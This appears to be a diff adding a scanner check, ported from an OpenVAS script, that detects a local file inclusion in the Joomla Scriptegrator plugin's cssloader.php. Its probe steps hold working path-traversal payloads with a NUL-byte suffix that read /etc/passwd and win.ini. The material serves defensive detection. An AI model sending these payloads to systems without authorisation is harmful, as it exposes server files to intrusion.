@@ -1,0 +1,102 @@
+# Joomla! Scriptegrator plugin cssloader.php files[] local file inclusion (no CVE)
+#
+# plugins/system/cdscriptegrator/libraries/highslide/css/cssloader.php includes the files named in files[]; a
+# traversal ending in a NUL byte plus ".css" reads arbitrary files.
+#
+# Detection (QoD 75), under the web root and /joomla:
+#   1. The traversal request for etc/passwd (or windows/win.ini) returns the file (the NVT's check).
+#   2. Control: the same request for a file that cannot exist must not return it, so catch-all servers are not reported.
+# The raw request is sent verbatim (HTTP/1.0) because an HTTP client would normalise the ../ sequence.
+#
+# Ported from OpenVAS/Greenbone NASL 2011/gb_joomla_scriptegrator_plugin_lfi_vuln.nasl (GPL-2.0-only)
+# (OID 1.3.6.1.4.1.25623.1.0.802026); improvement: nonexistent-file control.
+uid: be51fa5a-7b91-44ed-b60a-a058f5cf34c0
+name: "Joomla! Scriptegrator plugin cssloader.php local file inclusion"
+description: |
+  The Scriptegrator system plugin for Joomla! ships a cssloader.php script that includes the files named in its
+  files[] parameter without sanitising them, so a traversal sequence ending in a NUL byte and .css reads local files.
+
+  This check requests cssloader.php under the web root and /joomla with a traversal to /etc/passwd or
+  windows/win.ini and reports the plugin when the reply holds the file. The same request for a file that cannot
+  exist must not return one. The requests only read.
+cves: []
+severity: high
+category: file-read
+confidence_base: 0.30
+tags: [joomla, scriptegrator, lfi, php, traversal]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  - "https://www.securityfocus.com/bid/47670"
+  # OpenVAS/Greenbone NASL 2011/gb_joomla_scriptegrator_plugin_lfi_vuln.nasl (GPL-2.0-only)
+
+steps:
+  - id: gen
+    action: script
+    code: |
+      #{ ctl: "noctis" + rand_hex(6) }
+    store_as: g
+
+  - id: init-pw
+    action: set_var
+    var_name: pw
+    var_value: {connected: false, banner: ""}
+    loop:
+      var: dir
+      over: ["", "/joomla"]
+
+  - id: init-wi
+    action: set_var
+    var_name: wi
+    var_value: {connected: false, banner: ""}
+
+  - id: init-ctl
+    action: set_var
+    var_name: ctl
+    var_value: {connected: false, banner: ""}
+
+  - id: probe-passwd
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET {{dir}}/plugins/system/cdscriptegrator/libraries/highslide/css/cssloader.php?files[]=../../../../../../../../../../../../../../../etc/passwd%00.css HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    store_as: pw
+
+  - id: probe-winini
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET {{dir}}/plugins/system/cdscriptegrator/libraries/highslide/css/cssloader.php?files[]=../../../../../../../../../../../../../../../windows/win.ini%00.css HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    store_as: wi
+
+  - id: control
+    action: tcp_connect
+    port: "{{port}}"
+    condition: 'pw.connected || wi.connected'
+    send: "GET {{dir}}/plugins/system/cdscriptegrator/libraries/highslide/css/cssloader.php?files[]=../../../../../../../../../../../../../../../etc/{{g.ctl}}%00.css HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    store_as: ctl
+
+  - id: check
+    action: script
+    code: |
+      let p = if type_of(pw.banner) == "string" { pw.banner } else { "" };
+      let w = if type_of(wi.banner) == "string" { wi.banner } else { "" };
+      let c = if type_of(ctl.banner) == "string" { ctl.banner } else { "" };
+      let hit = ereg("root:.*:0:[01]:", p) || ereg("(?i)\\[(fonts|extensions|mci extensions)\\]", w);
+      let bad = ereg("root:.*:0:[01]:", c) || ereg("(?i)\\[(fonts|extensions|mci extensions)\\]", c);
+      #{ ok: hit && ctl.connected && !bad }
+    store_as: res
+
+  - id: report
+    action: match
+    source: res.ok
+    pattern: "^true$"
+    condition: "res.ok"
+    on_match:
+      finding:
+        title: "Joomla! Scriptegrator plugin cssloader.php local file inclusion"
+        description: "cssloader.php of the Scriptegrator plugin returned a local file for a traversal in files[], while the same request for a file that does not exist did not."
+        remediation: "Remove or update the Scriptegrator plugin."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "GET {{dir}}/plugins/system/cdscriptegrator/libraries/highslide/css/cssloader.php with a traversal in files[] returned a local file"
+      stop: true
